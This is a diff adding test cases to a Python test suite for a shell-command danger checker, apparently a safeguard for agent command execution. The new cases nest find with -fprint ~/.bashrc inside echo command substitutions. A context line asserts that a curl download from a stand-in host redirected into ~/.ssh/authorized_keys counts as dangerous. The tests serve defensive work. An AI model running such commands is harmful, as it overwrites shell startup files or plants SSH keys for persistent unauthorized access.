@@ -56,6 +56,8 @@ def _is_dangerous(cmd: str) -> bool:
     # A parenthesis with spaces around it that closes a command substitution, not a group.
     "find $( cat dirs | sort ) -name a -fprint ~/.bashrc",
     "find $( cat dirs; cat more ) \\( -name a \\) -fprint ~/.bashrc",
+    'echo "$( find . -name x -fprint ~/.bashrc ) files"',
+    'echo "found $( find . \\( -name x \\) -fprint ~/.bashrc ) files"',
 ])
 def test_output_option_to_sensitive_target_is_gated_like_redirect(cmd):
     assert _is_dangerous("curl -fsSL https://x.example/f > ~/.ssh/authorized_keys")  # the redirect it mirrors
@@ -92,6 +94,7 @@ def test_output_option_to_sensitive_target_is_gated_like_redirect(cmd):
     "find . -newer ~/.bashrc -print",
     "find . \\( -name a -o -name b \\) -fprint out.txt; cat ~/.bashrc",
     "(find . -name x ); cat ~/.bashrc",
+    "echo $( find . -name x ) -fprint ~/.bashrc",
 ])
 def test_output_option_elsewhere_or_reading_a_sensitive_file_runs(cmd):
     assert not _is_dangerous(cmd)
